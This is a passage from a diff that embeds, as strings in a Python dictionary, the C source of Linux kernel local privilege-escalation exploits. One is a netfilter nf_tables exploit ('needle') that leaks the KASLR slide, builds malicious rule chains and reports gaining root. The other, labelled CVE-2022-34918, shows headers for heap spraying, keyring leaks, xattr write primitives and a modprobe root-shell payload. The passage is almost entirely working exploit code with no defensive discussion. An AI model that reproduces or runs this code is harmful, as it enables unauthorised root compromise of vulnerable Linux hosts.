+int pwn(struct mnl_socket* nl, unsigned long regs, unsigned long instr) 
+{
+    char *table_name = "exploit_table", 
+         *base_chain_name = "base_chain",
+         *final_chain_name = "final_chain",
+         *dev_name = "eth0";
+         
+    int seq = time(NULL);
+
+    if (create_table(nl, table_name, NFPROTO_NETDEV, &seq, NULL) == -1) {
+        perror("[-] Failed creating table");
+        exit(EXIT_FAILURE);
+    }
+    printf("[+] Created nft %s\n", table_name);
+
+    struct unft_base_chain_param bp;
+    bp.hook_num = NF_INET_PRE_ROUTING;
+    bp.prio = 10;
+    if (create_chain(nl, table_name, base_chain_name, dev_name, NFPROTO_NETDEV, &bp, &seq, NULL)) {
+        perror("[-] Failed creating base chain");
+        exit(EXIT_FAILURE);
+    }
+    printf("[+] Created base chain %s\n", base_chain_name);
+
+    if (create_chain(nl, table_name, final_chain_name, dev_name, NFPROTO_NETDEV, NULL, &seq, NULL)) {
+        perror("[-] Failed creating final chain");
+        exit(EXIT_FAILURE);
+    }
+    printf("[+] Created final chain %s\n", final_chain_name);
+
+    char jmp_chain_name[5];
+    for (int i = 0; i < 6; i++) {
+        sprintf(jmp_chain_name, "%d", i);
+        if (create_chain(nl, table_name, jmp_chain_name, dev_name, NFPROTO_NETDEV, NULL, &seq, NULL)) {
+            perror("[-] Failed creating jmp chain");
+            exit(EXIT_FAILURE);
+        }
+        printf("[+] Created jmp chain %s\n", jmp_chain_name);
+    }
+
+    if (create_base_chain_rule_pwn(nl, table_name, base_chain_name, NFPROTO_NETDEV, NULL, &seq)) {
+        perror("[-] Failed creating base chain rule");
+        exit(EXIT_FAILURE);
+    }
+
+    puts("[+] Successfully created base_chain rule!");
+    for (int i = 0; i < 6; i++) {
+        sprintf(jmp_chain_name, "%d", i);
+        if (create_jmp_chain_rule(nl, table_name, jmp_chain_name, NFPROTO_NETDEV, NULL, &seq)) {
+            perror("[-] Failed creating jmp chain rule");
+            exit(EXIT_FAILURE);
+        }
+        puts("[+] Successfully created jmp chain rule!");
+    }
+
+    uint8_t offset = 19, len = 4, vlan_hlen = 4;
+    uint8_t ethlen = len - offset + len - VLAN_ETH_HLEN + vlan_hlen;
+    if (create_final_chain_rule(nl, table_name, final_chain_name, NFPROTO_NETDEV, NULL, &seq, offset, len, regs, instr)) {
+        perror("[-] Failed creating final chain rule");
+        return EXIT_FAILURE;
+    }
+    printf("[+] offset: %hhu & len: %hhu & ethlen = %hhu\n", offset, len, ethlen);
+    puts("[+] Successfully created exploit chain rule!");
+
+    if (send_packet() == 0) {
+        // Please do not interrupt
+        system("nft delete table netdev exploit_table");
+        puts("[+] Exploit triggered");
+        if (privesc() == 0) {
+            puts("[+] Got root, you can now login as \"needle:needle\"");
+            return EXIT_SUCCESS;
+        }
+    }
+    return EXIT_FAILURE;
+}''',
+    'exploit.h': r'''#pragma once
+#include <stdint.h>
+#include <sys/socket.h>
+#define TMP_WINDPROBE   0x6e69772f706d742f
+#define INSTR_BASE      0xffffffff81a4fe94
+
+#pragma pack(push,1)
+struct jumpstack_t {
+    unsigned char init;
+    unsigned long rule;
+    unsigned long last_rule;
+    unsigned long expr;
+    //unsigned long ops;
+    unsigned long pivot;
+    unsigned char pad[31];
+};
+#pragma pack(pop)
+
+int create_base_chain_rule_pwn(struct mnl_socket* nl, char* table_name, char* chain_name, uint16_t family, uint64_t* handle, int* seq);
+int create_base_chain_rule_pwn(struct mnl_socket* nl, char* table_name, char* chain_name, uint16_t family, uint64_t* handle, int* seq);
+int create_base_chain_rule_leak(struct mnl_socket* nl, char* table_name, char* chain_name, uint16_t family, uint64_t* handle, int* seq);
+int create_exploit_chain_rule_leak(struct mnl_socket* nl, char* table_name, char* chain_name, uint16_t family, uint64_t* handle, int* seq, uint8_t offset, uint8_t len);
+int create_jmp_chain_rule(struct mnl_socket* nl, char* table_name, char* chain_name, uint16_t family, uint64_t* handle, int* seq);
+int create_final_chain_rule(struct mnl_socket* nl, char* table_name, char* chain_name, uint16_t family, uint64_t* handle, int* seq, uint8_t offset, uint8_t len, unsigned long regs, unsigned long instr);
+int pwn(struct mnl_socket* nl, unsigned long regs, unsigned long instr);
+int privesc();''',
+    'helpers.c': r'''/*
+ * ----------------------------------------------------------------------------
+ * "THE BEER-WARE LICENSE" (Revision 42):
+ * David Bouman (pql) wrote this file.  As long as you retain this notice you
+ * can do whatever you want with this stuff. If we meet some day, and you think
+ * this stuff is worth it, you can buy me a beer in return.   Signed, David.
+ * ----------------------------------------------------------------------------
+ */
+
+#define _GNU_SOURCE
+#include <stdlib.h>
+#include <time.h>
+#include <string.h>
+#include <arpa/inet.h>
+#include <stdint.h>
+#include <linux/netfilter.h>
+#include <linux/netfilter/nf_tables.h>
+#include <linux/netfilter/nfnetlink.h>
+#include <libmnl/libmnl.h>
+#include <libnftnl/table.h>
+#include <libnftnl/chain.h>
+#include <libnftnl/rule.h>
+#include <libnftnl/set.h>
+#include <libnftnl/expr.h>
+#include <net/if.h>
+#include <linux/if_packet.h>
+#include <fcntl.h>
+#include <limits.h>
+
+#include "helpers.h"
+
+unsigned long read_from_file(int line) {
+    int fd;
+    char buf[20];
+    unsigned long result;
+    char *endptr;
+    
+    fd = open("reg.log", O_RDONLY);
+    if (fd == -1) {
+        perror("open");
+        exit(1);
+    }
+
+    if (read(fd, buf, sizeof(buf)) == -1) {
+        perror("read");
+        close(fd);
+        exit(1);
+    }
+
+    if (line == 1 && read(fd, buf, sizeof(buf)) == -1) {
+        perror("read");
+        close(fd);
+        exit(1);
+    }
+    
+    result = strtoul(buf, &endptr, 16);
+    if (result == ULONG_MAX && endptr == buf) {
+        fprintf(stderr, "strtoul: invalid argument\n");
+        close(fd);
+        exit(1);
+    }
+    close(fd);
+    return result;
+}
+
+static uint64_t default_batch_req_handler(struct mnl_socket* nl, int portid, int table_seq)
+{
+    char buf[MNL_SOCKET_BUFFER_SIZE];
+
+    int ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+
+    while (ret > 0) {
+        ret = mnl_cb_run(buf, ret, table_seq, portid, NULL, NULL);
+        if (ret <= 0) break;
+        ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+    }
+    return ret;
+}
+
+int64_t send_batch_request(struct mnl_socket* nl, uint16_t msg, uint16_t msg_flags, uint16_t family, void** object, int* seq, uint64_t (*result_handler)(struct mnl_socket*, int, int))
+{
+    char buf[MNL_SOCKET_BUFFER_SIZE];
+    struct mnl_nlmsg_batch* batch = mnl_nlmsg_batch_start(buf, sizeof buf);
+    uint8_t msg_type = msg & 0xff;
+    uint8_t nft_type = (msg >> 8) & 0xff;
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), (*seq)++);
+    mnl_nlmsg_batch_next(batch);
+    int table_seq = *seq;
+    struct nlmsghdr* nlh;
+
+    if (result_handler == NULL) {
+        result_handler = default_batch_req_handler;
+    }
+
+    nlh = nftnl_nlmsg_build_hdr(
+        mnl_nlmsg_batch_current(batch),
+        msg_type, family,
+        msg_flags | NLM_F_ACK, (*seq)++
+    );
+
+    switch(nft_type) {
+        case NFT_TYPE_TABLE:
+            nftnl_table_nlmsg_build_payload(nlh, *object);
+            nftnl_table_free(*object);
+            break;
+        case NFT_TYPE_CHAIN:
+            nftnl_chain_nlmsg_build_payload(nlh, *object);
+            nftnl_chain_free(*object);
+            break;
+        case NFT_TYPE_RULE:
+            nftnl_rule_nlmsg_build_payload(nlh, *object);
+            nftnl_rule_free(*object);
+            break;
+        case NFT_TYPE_SET:
+            nftnl_set_nlmsg_build_payload(nlh, *object);
+            nftnl_set_free(*object);
+            break;
+        default:
+            return -1;
+    }
+
+    *object = NULL;
+
+    mnl_nlmsg_batch_next(batch);
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), (*seq)++);
+    mnl_nlmsg_batch_next(batch);
+
+    int ret = mnl_socket_sendto(
+        nl,
+        mnl_nlmsg_batch_head(batch),
+        mnl_nlmsg_batch_size(batch)
+    );
+
+    if (ret < 0) {
+        perror("mnl_socket_send");
+        return -1;
+    }
+
+    int portid = mnl_socket_get_portid(nl);
+
+    mnl_nlmsg_batch_stop(batch);
+
+    result_handler(nl, portid, table_seq);
+}
+
+struct nftnl_table* build_table(char* name, uint16_t family)
+{
+    struct nftnl_table* t = nftnl_table_alloc();
+    
+    nftnl_table_set_u32(t, NFTNL_TABLE_FAMILY, family);
+    nftnl_table_set_str(t, NFTNL_TABLE_NAME, name);
+
+    return t;
+}
+
+struct nftnl_chain* build_chain(char* table_name, char* chain_name, char *dev_name, struct unft_base_chain_param* base_param)
+{
+    struct nftnl_chain* c;
+
+    c = nftnl_chain_alloc();
+
+    nftnl_chain_set_str(c, NFTNL_CHAIN_NAME, chain_name);
+    nftnl_chain_set_str(c, NFTNL_CHAIN_TABLE, table_name);
+    if (dev_name) 
+        nftnl_chain_set_str(c, NFTNL_CHAIN_DEV, dev_name);
+
+    if (base_param) {
+        nftnl_chain_set_u32(c, NFTNL_CHAIN_HOOKNUM, base_param->hook_num);
+        nftnl_chain_set_u32(c, NFTNL_CHAIN_PRIO, base_param->prio);
+    }
+
+    return c;
+}
+
+struct nftnl_rule* build_rule(char* table_name, char* chain_name, uint16_t family, uint64_t* handle)
+{
+    struct nftnl_rule* r = NULL;
+    uint8_t proto;
+    
+    r = nftnl_rule_alloc();
+
+    nftnl_rule_set_str(r, NFTNL_RULE_TABLE, table_name);
+    nftnl_rule_set_str(r, NFTNL_RULE_CHAIN, chain_name);
+    nftnl_rule_set_u32(r, NFTNL_RULE_FAMILY, family);
+    
+    if (handle) {
+        nftnl_rule_set_u64(r, NFTNL_RULE_POSITION, *handle);
+    }
+
+    return r;
+}
+
+struct nftnl_set* build_set(char *table_name, char *set_name, uint16_t family)
+{
+    // Create a new set object
+    struct nftnl_set *set = nftnl_set_alloc();
+
+    nftnl_set_set_str(set, NFTNL_SET_TABLE, table_name);
+    nftnl_set_set_str(set, NFTNL_SET_NAME, set_name);
+    nftnl_set_set_u32(set, NFTNL_SET_FLAGS, NFT_SET_MAP);
+    nftnl_set_set_u32(set, NFTNL_SET_DATA_TYPE, NFT_DATA_VALUE);
+    nftnl_set_set_u32(set, NFTNL_SET_KEY_LEN, 4);
+    nftnl_set_set_u32(set, NFTNL_SET_DATA_LEN, 4);
+    nftnl_set_set_u32(set, NFTNL_SET_FAMILY, family);
+    nftnl_set_set_u32(set, NFTNL_SET_ID, 1);
+
+    //nftnl_set_add_expr(set, expr);
+    return set;
+}
+
+#define NFTA_BITWISE_OP NFTA_BITWISE_XOR + 1
+#define NFTA_BITWISE_DATA NFTA_BITWISE_OP + 1
+
+void rule_add_bit_shift(
+    struct nftnl_rule* r, uint32_t shift_type, uint32_t bitwise_len,
+    uint32_t bitwise_sreg, uint32_t bitwise_dreg, void* data, uint32_t data_len)
+{
+    
+    if(bitwise_len > 0xff) {
+        puts("bitwise_len > 0xff");
+        exit(EXIT_FAILURE);
+    }
+
+    struct nftnl_expr* e;
+    e = nftnl_expr_alloc("bitwise");
+
+    nftnl_expr_set_u32(e, NFTA_BITWISE_SREG, bitwise_sreg);
+    nftnl_expr_set_u32(e, NFTA_BITWISE_DREG, bitwise_dreg);
+    nftnl_expr_set_u32(e, NFTA_BITWISE_OP, shift_type);
+    nftnl_expr_set_u32(e, NFTA_BITWISE_LEN, bitwise_len);
+    nftnl_expr_set_data(e, NFTA_BITWISE_DATA, data, data_len);
+
+    nftnl_rule_add_expr(r, e);
+}
+
+void rule_add_memcpy(struct nftnl_rule* r, uint32_t len, uint32_t sreg, uint32_t dreg)
+{
+    uint32_t data = 0;
+    rule_add_bit_shift(r, NFT_BITWISE_LSHIFT, len, sreg, dreg, &data, sizeof(data));
+}
+
+void rule_add_dynset(struct nftnl_rule* r, char *set_name, uint32_t reg_key, uint32_t reg_data)
+{
+    struct nftnl_expr *expr = nftnl_expr_alloc("dynset");
+    nftnl_expr_set_str(expr, NFTNL_EXPR_DYNSET_SET_NAME, set_name);
+    nftnl_expr_set_u32(expr, NFTNL_EXPR_DYNSET_OP, NFT_DYNSET_OP_UPDATE);
+    nftnl_expr_set_u32(expr, NFTNL_EXPR_DYNSET_SET_ID, 1);
+    nftnl_expr_set_u32(expr, NFTNL_EXPR_DYNSET_SREG_KEY, reg_key);
+    nftnl_expr_set_u32(expr, NFTNL_EXPR_DYNSET_SREG_DATA, reg_data);
+    nftnl_rule_add_expr(r, expr);
+}
+
+void rule_add_lookup(struct nftnl_rule* r, char *set_name, uint32_t reg_key, uint32_t reg_data)
+{
+    struct nftnl_expr *expr = nftnl_expr_alloc("lookup");
+    nftnl_expr_set_str(expr, NFTNL_EXPR_LOOKUP_SET, set_name);
+    nftnl_expr_set_u32(expr, NFTNL_EXPR_LOOKUP_SET_ID, 1);
+    nftnl_expr_set_u32(expr, NFTNL_EXPR_LOOKUP_SREG, reg_key);
+    nftnl_expr_set_u32(expr, NFTNL_EXPR_LOOKUP_DREG, reg_data);
+    nftnl_rule_add_expr(r, expr);
+}
+
+void rule_add_payload(struct nftnl_rule* r, uint32_t base, uint32_t offset, uint32_t len, uint32_t dreg)
+{
+    struct nftnl_expr* e;
+    e = nftnl_expr_alloc("payload");
+
+    nftnl_expr_set_u32(e, NFTNL_EXPR_PAYLOAD_BASE, base);
+    nftnl_expr_set_u32(e, NFTNL_EXPR_PAYLOAD_OFFSET, offset);
+    nftnl_expr_set_u32(e, NFTNL_EXPR_PAYLOAD_LEN, len);
+    nftnl_expr_set_u32(e, NFTNL_EXPR_PAYLOAD_DREG, dreg);
+
+    nftnl_rule_add_expr(r, e);
+}
+
+void rule_add_cmp(struct nftnl_rule* r, uint32_t op, uint32_t sreg, void* data, size_t data_len)
+{
+    struct nftnl_expr* e;
+    e = nftnl_expr_alloc("cmp");
+
+    nftnl_expr_set_u32(e, NFTA_CMP_OP, op);
+    nftnl_expr_set_u32(e, NFTA_CMP_SREG, sreg);
+    nftnl_expr_set_data(e, NFTA_CMP_DATA, data, data_len);
+
+    nftnl_rule_add_expr(r, e);
+}
+
+void rule_add_immediate_data(struct nftnl_rule* r, uint32_t dreg, void* data, size_t data_len)
+{
+    struct nftnl_expr* e;
+    
+    e = nftnl_expr_alloc("immediate");
+
+    nftnl_expr_set_u32(e, NFTA_IMMEDIATE_DREG, dreg);
+    nftnl_expr_set_data(e, NFTA_IMMEDIATE_DATA, data, data_len);
+
+    nftnl_rule_add_expr(r, e);
+}
+
+void rule_add_immediate_verdict(struct nftnl_rule* r, uint32_t verdict, char* chain_name)
+{
+    struct nftnl_expr* e;
+    e = nftnl_expr_alloc("immediate");
+
+    // dreg = 0 -> verdict
+    nftnl_expr_set_u32(e, NFTA_IMMEDIATE_DREG, NFT_REG_VERDICT); 
+    nftnl_expr_set_u32(e, NFTNL_EXPR_IMM_VERDICT, verdict);
+    if (verdict == NFT_GOTO || verdict == NFT_JUMP) {
+        nftnl_expr_set_str(e, NFTNL_EXPR_IMM_CHAIN, chain_name);
+    }
+
+    nftnl_rule_add_expr(r, e);
+}
+
+int create_table(struct mnl_socket* nl, char* name, uint16_t family, int* seq, uint64_t (*result_handler)(struct mnl_socket*, int, int))
+{
+    struct nftnl_table* t = build_table(name, family);
+
+    return send_batch_request(
+        nl,
+        NFT_MSG_NEWTABLE | (NFT_TYPE_TABLE << 8),
+        NLM_F_CREATE, family, (void**)&t, seq,
+        result_handler
+    );
+}
+
+int create_set(struct mnl_socket* nl, char *table_name, char* name, uint16_t family, int* seq, uint64_t (*result_handler)(struct mnl_socket*, int, int))
+{
+    struct nftnl_set* s = build_set(table_name, name, family);
+    
+    return send_batch_request(
+        nl,
+        NFT_MSG_NEWSET | (NFT_TYPE_SET << 8),
+        NLM_F_CREATE, family, (void**)&s, seq,
+        result_handler
+    );
+}
+
+int create_chain(struct mnl_socket* nl, char* chain_name, char* table_name, char* dev_name, uint16_t family, struct unft_base_chain_param* base_param, int* seq, uint64_t (*result_handler)(struct mnl_socket*, int, int))
+{
+    struct nftnl_chain* c = build_chain(chain_name, table_name, dev_name, base_param);
+
+    return send_batch_request(
+        nl,
+        NFT_MSG_NEWCHAIN | (NFT_TYPE_CHAIN << 8),
+        NLM_F_CREATE, family, (void**)&c, seq,
+        result_handler  
+    );
+}
+
+int send_packet() 
+{
+    int sockfd;
+    struct sockaddr_in addr;
+    char buffer[] = "This is a test message";
+    char *interface_name = "vlan.10";  // double-tagged packet
+    int interface_index;
+    struct ifreq ifr;
+    memset(&ifr, 0, sizeof(ifr));
+    memcpy(ifr.ifr_name, interface_name, MIN(strlen(interface_name) + 1, sizeof(ifr.ifr_name)));
+
+    sockfd = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+    if (sockfd < 0) {
+        perror("[-] Error creating socket");
+        return 1;
+    }
+ 
+    // Set the SO_BINDTODEVICE socket option
+    if (setsockopt(sockfd, SOL_SOCKET, SO_BINDTODEVICE, (void *)&ifr, sizeof(ifr)) < 0) {
+        perror("[-] Error setting SO_BINDTODEVICE socket option");
+        return 1;
+    }
+
+    memset(&addr, 0, sizeof(addr));
+    addr.sin_family = AF_INET;
+    addr.sin_addr.s_addr = inet_addr("192.168.123.123");  // random destination
+    addr.sin_port = htons(1337); 
+    
+    // Send the UDP packet
+    if (sendto(sockfd, buffer, sizeof(buffer), 0, (struct sockaddr*)&addr, sizeof(addr)) < 0) {
+        perror("[-] Error sending UDP packet");
+        return 1;
+    }
+
+    close(sockfd);
+    return 0;
+}''',
+    'helpers.h': r'''/*
+ * ----------------------------------------------------------------------------
+ * "THE BEER-WARE LICENSE" (Revision 42):
+ * David Bouman (pql) wrote this file.  As long as you retain this notice you
+ * can do whatever you want with this stuff. If we meet some day, and you think
+ * this stuff is worth it, you can buy me a beer in return.   Signed, David.
+ * ----------------------------------------------------------------------------
+ */
+
+#pragma once
+#include <stdint.h>
+#define MIN(a, b) ((a) < (b) ? (a) : (b))
+#define VLAN_HLEN	    4
+#define VLAN_ETH_HLEN   18
+
+enum nft_types {
+    NFT_TYPE_TABLE = 0,
+    NFT_TYPE_CHAIN,
+    NFT_TYPE_RULE,
+    NFT_TYPE_SET
+};
+
+enum mode {
+    LEAK_ONLY = 1,
+    LEAK_AND_PWN
+};
+
+struct unft_base_chain_param {
+    uint32_t hook_num;
+    uint32_t prio;
+};
+
+// build helpers
+struct nftnl_table* build_table(char* name, uint16_t family);
+struct nftnl_chain* build_chain(char* table_name, char* chain_name, char* dev_name, struct unft_base_chain_param* base_param);
+struct nftnl_rule* build_rule(char* table_name, char* chain_name, uint16_t family, uint64_t* handle);
+struct nftnl_set* build_set(char *table_name, char *set_name, uint16_t family);
+
+// create helpers (actually commits to the kernel)
+int64_t send_batch_request(struct mnl_socket* nl, uint16_t msg, uint16_t msg_flags, uint16_t family, void** object, int* seq, uint64_t (*handler)(struct mnl_socket*, int, int));
+
+int create_table(struct mnl_socket* nl, char* name, uint16_t family, int* seq, uint64_t (*result_handler)(struct mnl_socket*, int, int));
+int create_chain(struct mnl_socket* nl, char* chain_name, char* table_name, char* dev_name, uint16_t family, struct unft_base_chain_param* base_param, int* seq, uint64_t (*result_handler)(struct mnl_socket*, int, int));
+int create_set(struct mnl_socket* nl, char *table_name, char* name, uint16_t family, int* seq, uint64_t (*result_handler)(struct mnl_socket*, int, int));
+
+// expression helpers
+void rule_add_bit_shift(
+    struct nftnl_rule* r, uint32_t shift_type, uint32_t bitwise_len,
+    uint32_t bitwise_sreg, uint32_t bitwise_dreg, void* data, uint32_t data_len);
+void rule_add_memcpy(struct nftnl_rule* r, uint32_t len, uint32_t sreg, uint32_t dreg);
+void rule_add_payload(struct nftnl_rule* r, uint32_t base, uint32_t offset, uint32_t len, uint32_t dreg);
+void rule_add_cmp(struct nftnl_rule* r, uint32_t op, uint32_t sreg, void* data, size_t data_len);
+void add_payload(struct nftnl_rule *r, uint32_t base, uint32_t dreg, uint32_t offset, uint32_t len);
+void rule_add_dynset(struct nftnl_rule* r, char *set_name, uint32_t reg_key, uint32_t reg_data);
+void rule_add_lookup(struct nftnl_rule* r, char *set_name, uint32_t reg_key, uint32_t reg_data);
+void rule_add_immediate_data(struct nftnl_rule* r, uint32_t dreg, void* data, size_t data_len);
+void rule_add_immediate_verdict(struct nftnl_rule* r, uint32_t verdict, char* chain_name);
+
+int send_packet();
+unsigned long read_from_file(int line);''',
+    'needle.c': r'''#define _GNU_SOURCE 1
+#include <time.h>
+#include <string.h>
+#include <errno.h>
+#include <unistd.h>
+#include <linux/netfilter.h>
+#include <stdio.h>
+#include <sys/types.h>
+#include <sys/socket.h>
+#include <stdlib.h>
+#include <libmnl/libmnl.h>
+#include <libnftnl/table.h>
+#include <libnftnl/chain.h>
+#include <libnftnl/set.h>
+#include <libnftnl/rule.h>
+#include <libnftnl/expr.h>
+#include <limits.h>
+#include <sched.h>
+
+#include "helpers.h"
+#include "exploit.h"
+
+int main(int argc, char** argv, char** envp)
+{
+    // Use unique thread stack
+    cpu_set_t set;
+    CPU_ZERO(&set);
+    CPU_SET(0, &set);
+    sched_setaffinity(getpid(), sizeof(cpu_set_t), &set);
+    
+    enum mode choice;
+    
+    // cool trick from https://github.com/pqlx/CVE-2022-1015/blob/master/pwn.c
+    if (argc < 2) {
+        puts("[+] Dropping into network namespace");
+    
+        char* new_argv[] = {
+            "/usr/bin/unshare",
+            "-Urn",
+            argv[0],
+            "EXPLOIT",
+            NULL
+        };
+
+        execve(new_argv[0], new_argv, envp);
+        puts("Couldn't start unshare wrapper..");
+        puts("Recompile the exploit with an appropriate unshare path.");
+        exit(EXIT_FAILURE);
+    }
+    if (strcmp("EXPLOIT", argv[1])) {
+        puts("[-] Something went wrong...");
+        exit(EXIT_FAILURE);
+    }
+    
+    puts("Choose an option:");
+    puts("  1. Leak kernel TEXT address and regs address");
+    puts("  2. Run the exploit");
+    
+    scanf("%d",  (int *) &choice);
+
+    char *table_name = "mytable", 
+         *base_chain_name = "base_chain",
+         *exploit_chain_name = "exploit_chain",
+         *set_name = "myset12",
+         *dev_name = "eth0";
+
+    puts("[+] Setting up the network namespace environment");
+    system("./setup.sh");
+
+    struct mnl_socket* nl = mnl_socket_open(NETLINK_NETFILTER);
+    if (mnl_socket_bind(nl, 0, MNL_SOCKET_AUTOPID) < 0) {
+        perror("[-] mnl_socket_bind");
+        puts("[-] Check your CAP_NET_ADMIN capability");
+        exit(EXIT_FAILURE);
+    }
+
+    // Wait for local traffic to cool down
+    sleep(5);
+    
+    int seq = time(NULL);
+    if (create_table(nl, table_name, NFPROTO_NETDEV, &seq, NULL) == -1) {
+        perror("[-] Failed creating table");
+        exit(EXIT_FAILURE);
+    }
+    printf("[+] Created table %s\n", table_name);
+
+    struct unft_base_chain_param bp;
+    // NF_INET_PRE_ROUTING and NF_BR_LOCAL_IN shoud also work
+    bp.hook_num = NF_NETDEV_INGRESS;
+    bp.prio = INT_MIN;
+    if (create_chain(nl, table_name, base_chain_name, dev_name, NFPROTO_NETDEV, &bp, &seq, NULL)) {
+        perror("[-] Failed creating base chain");
+        exit(EXIT_FAILURE);
+    }
+    printf("[+] Created base chain %s\n", base_chain_name);
+
+    if (create_chain(nl, table_name, exploit_chain_name, dev_name, NFPROTO_NETDEV, NULL, &seq, NULL)) {
+        perror("[-] Failed creating exploit chain");
+        exit(EXIT_FAILURE);
+    }
+    printf("[+] Created exploit chain %s\n", base_chain_name);
+
+    if (create_set(nl, table_name, set_name, NFPROTO_NETDEV, &seq, NULL)) {
+        perror("[-] Failed creating set");
+        exit(EXIT_FAILURE);
+    }
+    printf("[+] Created exploit set\n");
+    
+    if (create_base_chain_rule_leak(nl, table_name, base_chain_name, NFPROTO_NETDEV, NULL, &seq)) {
+        perror("[-] Failed creating base chain rule");
+        exit(EXIT_FAILURE);
+    }
+    printf("[+] Created base chain rule\n");
+
+    uint8_t offset = 19, len = 4, vlan_hlen = 4;
+    uint8_t ethlen = len - offset + len - VLAN_ETH_HLEN + vlan_hlen;
+    unsigned long found_addr;
+    unsigned long found_instr;
+    if (create_exploit_chain_rule_leak(nl, table_name, exploit_chain_name, NFPROTO_NETDEV, NULL, &seq, offset, len)) {
+        perror("[-] Failed creating base chain rule");
+        return EXIT_FAILURE;
+    }
+    printf("[+] offset: %hhu & len: %hhu & ethlen = %hhu\n", offset, len, ethlen);
+    puts("[+] Successfully created exploit chain rule!");
+    if (send_packet() == 0) {
+        system("nft list map netdev mytable myset12 | ./run.sh > reg.log");
+        found_addr = read_from_file(0);
+        found_instr = read_from_file(1);
+        printf("[+] Found regs address: 0x%lx\n", found_addr);
+        printf("[+] Found nft_do_chain address: 0x%lx\n", found_instr);
+        printf("[+] KASLR slide: 0x%lx\n", found_instr - INSTR_BASE);
+        system("nft delete table netdev mytable");
+    }
+
+    if (choice == LEAK_AND_PWN) {
+        printf("[+] Inserting the needle into address 0x%lx\n", found_addr);
+        sleep(5);
+        return pwn(nl, found_addr, found_instr);
+    }
+    return EXIT_SUCCESS;
+}
+''',
+}
+
+CVE_2022_34918_FILES = {
+    'inc/keyring.h': r'''#ifndef _KEYRING_H_
+#define _KEYRING_H_
+
+#include <stdint.h>
+#include <unistd.h>
+#include <sys/syscall.h>
+
+#define IO_RING_CTX_REF_FREE_OFFSET 0x3dfa00
+
+#define IO_RSRC_NODE_REF_ZERO_OFFSET 0x3e04f0
+
+#define KEY_DESC_MAX_SIZE 40
+
+#define PREFIX_BUF_LEN 16
+#define RCU_HEAD_LEN 16
+
+#define SPRAY_KEY_SIZE 50
+
+#define PHYSMAP_MASK 0xffffffff00000000
+
+struct keyring_payload {
+    uint8_t prefix[PREFIX_BUF_LEN];
+    uint8_t rcu_buf[RCU_HEAD_LEN];
+    unsigned short len;
+};
+
+struct leak {
+    long kaslr_base;
+    long physmap_base;
+};
+
+typedef int32_t key_serial_t;
+
+static inline key_serial_t add_key(const char *type, const char *description, const void *payload, size_t plen, key_serial_t ringid) {
+    return syscall(__NR_add_key, type, description, payload, plen, ringid);
+}
+
+static inline long keyctl(int operation, unsigned long arg2, unsigned long arg3, unsigned long arg4, unsigned long arg5) {
+    return syscall(__NR_keyctl, operation, arg2, arg3, arg4, arg5);
+}
+
+key_serial_t *spray_keyring(uint32_t spray_size);
+struct leak *get_keyring_leak(key_serial_t *id_buffer, uint32_t id_buffer_size);
+void release_keys(key_serial_t *id_buffer, uint32_t id_buffer_size);
+
+#endif /* _KEYRING_H_ */
+''',
+    'inc/log.h': r'''#ifndef _LOG_H_
+#define _LOG_H_
+
+#include <stdlib.h>
+
+#define do_error_exit(msg) do {perror("[-] " msg); exit(EXIT_FAILURE); } while(0)
+
+#endif /* _LOG_H_ */
+''',
+    'inc/modprobe.h': r'''#ifndef _MODPROBE_H_
+#define _MODPROBE_H_
+
+void setup_modprobe_payload(void);
+void get_root_shell(void);
+void prepare_root_shell(void);
+
+#endif /* _MODPROBE_H_ */
+''',
+    'inc/netlink.h': r'''#ifndef _NETLINK_H_
+#define _NETLINK_H_
+
+#include <stdint.h>
+#include <linux/netlink.h>
+
+/* Netlink messages */
+
+#define NETLINK_RECEIVE_BUFFER_SIZE 4096
+
+struct nlmsghdr *get_batch_begin_nlmsg(void);
+struct nlmsghdr *get_batch_end_nlmsg(void);
+
+/* Netlink attributes */
+
+#define U32_NLA_SIZE (sizeof(struct nlattr) + sizeof(uint32_t))
+#define U64_NLA_SIZE (sizeof(struct nlattr) + sizeof(uint64_t))
+#define S8_NLA_SIZE (sizeof(struct nlattr) + 8)
+#define NLA_BIN_SIZE(x) (sizeof(struct nlattr) + x)
+#define NLA_ATTR(attr) ((void *)attr + NLA_HDRLEN)
+
+struct nlattr *set_nested_attr(struct nlattr *attr, uint16_t type, uint16_t data_len);
+struct nlattr *set_u32_attr(struct nlattr *attr, uint16_t type, uint32_t value);
+struct nlattr *set_u64_attr(struct nlattr *attr, uint16_t type, uint64_t value);
+struct nlattr *set_str8_attr(struct nlattr *attr, uint16_t type, const char name[8]);
+struct nlattr *set_binary_attr(struct nlattr *attr, uint16_t type, uint8_t *buffer, uint64_t buffer_size);
+
+#endif /* _NETLINK_H_ */
+''',
+    'inc/nf_tables.h': r'''#ifndef _NF_TABLES_H_
+#define _NF_TABLES_H_
+
+#include <stdint.h>
+
+#define TABLEMSG_SIZE NLMSG_SPACE(sizeof(struct nfgenmsg) + S8_NLA_SIZE)
+
+#define KMALLOC64_KEYLEN (64 - 8 - 12 - 16) // Max size - elemsize - sizeof(nft_set_ext)(align) - min datasize
+
+void create_table(int sock, const char *name);
+void create_set(int sock, const char *set_name, uint32_t set_keylen, uint32_t data_len, const char *table_name, uint32_t id);
+void add_elem_to_set(int sock, const char *set_name, uint32_t set_keylen, const char *table_name, uint32_t id, uint32_t data_len, uint8_t *data);
+
+#endif /* _NF_TABLES_H_ */
+''',
+    'inc/simple_xattr.h': r'''#ifndef _SIMPLE_XATTR_H_
+#define _SIMPLE_XATTR_H_
+
+#include <stdint.h>
+
+#define XATTR_FILE "/tmp/tmpfs/a"
+#define XATTR_VALUE "value"
+
+#define XATTR_DELETION_NAME "security.Iwanttoberoot"
+
+#define ATTRIBUTE_NAME_LEN 0x100
+#define COMMAND_MAX_LEN 0x100
+
+#define PREFIX_BUFFER_LEN 16
+
+struct write4_payload {
+    uint8_t prefix[PREFIX_BUFFER_LEN];
+    void *next;
+    void *prev;
+    uint8_t name_offset;
+} __attribute__((packed));
+
+void spray_simple_xattr(char *filename, uint32_t spray_size);
+void create_xattr(const char *filename, char *attribute_name);
+
+#endif /* _SIMPLE_XATTR_H_ */
+''',
+    'inc/uring.h': r'''#ifndef _URING_H_
+#define _URING_H_
+
+#include <stdint.h>
+#include <unistd.h>
+#include <sys/syscall.h>
+#include <linux/io_uring.h>
+
+#define SPRAY_NB_ENTRIES 10
+
+struct fd_uring {
+    int fd;
